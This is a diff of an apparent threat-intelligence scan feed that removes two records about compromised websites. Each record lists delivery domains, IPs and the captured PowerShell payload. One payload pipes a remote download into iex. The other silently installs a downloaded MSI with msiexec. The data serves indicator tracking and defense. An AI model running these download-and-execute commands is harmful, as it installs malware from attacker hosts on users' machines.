@@ -11836,47 +11836,5 @@
     ],
     "ReportId": "cmwv5qmo60dms0nmlx5k8gj36",
     "ScannedAt": "2026-11-24T20:38:56.659000+00:00"
-  },
-  {
-    "UrlDomain": "staging.uok.ac.rw",
-    "DeliveryUrl": [
-      "snccdn-framework.beer",
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "188.40.167.144"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/783f029f67e20c9d",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/783f029f67e20c9d'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/783f029f67e20c9d"
-    ],
-    "ReportId": "cmwv5lbd80dk00nmlcqi5wclc",
-    "ScannedAt": "2026-11-24T20:34:48.651000+00:00"
-  },
-  {
-    "UrlDomain": "blog.thecursedgroup.rf.gd",
-    "DeliveryUrl": [
-      "undatepu.com"
-    ],
-    "PayloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "IP": [
-      "185.27.134.252"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "ReportId": "cmwv5kxqk0djg0nmlm8i882tp",
-    "ScannedAt": "2026-11-24T20:34:31.079000+00:00"
   }
 ]
